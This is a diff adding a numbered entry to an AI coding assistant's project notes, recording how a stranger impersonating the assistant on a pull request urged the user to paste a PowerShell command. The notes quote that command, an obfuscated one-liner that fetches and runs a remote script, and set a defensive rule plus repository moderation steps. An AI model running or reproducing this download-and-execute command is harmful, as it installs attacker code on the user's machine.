@@ -215,3 +215,15 @@ which found four repositories sharing no code, copying it instead (the same rand
     kill takes every process under the run, and a retry waits for half the machine's memory back (at most 60 s). Its first run after:
     the view passed, then a turn for a view it was not drawing took 6.5 GB (0.7 here) and starved it; with `HZ` the test now does its own
     view only, and its peak here fell from 2.3 GB to 1.5.
+
+31. **Claude never asks the person to run anything on their computer** (11 Dec 2026; the person, after a stranger's comment on
+    a pull request, written as a fellow player's fix for Tethys's frame spikes, told them to paste
+    `iex (irm ("{0}slab.{1}bs" -f "sy","s"))` into PowerShell — a remote script fetched and run, the address split to pass the
+    scanners: *"Is there a way to prevent any malware attempts in the future? All this guy had to do was correctly name himself
+    after you and I'd have no idea."*). Claude builds, tests and pushes from its own session, so it never needs the person's
+    machine: no command for a terminal, PowerShell or the system, no download to open. The game's console in a preview tab is
+    the one exception (it runs in the page). So anything that asks them to run something is not Claude, however it is named;
+    and Claude's own posts come from the person's account or the Claude app (grey **bot** label, a `[bot]` name no person can
+    register), never a stranger's. Written into CLAUDE.md's "The person". Advised the same day: limit the repository's interactions to
+    collaborators (Settings → Moderation options → Interaction limits, at most six months at a time, so renewed), block the
+    account and delete the comment.
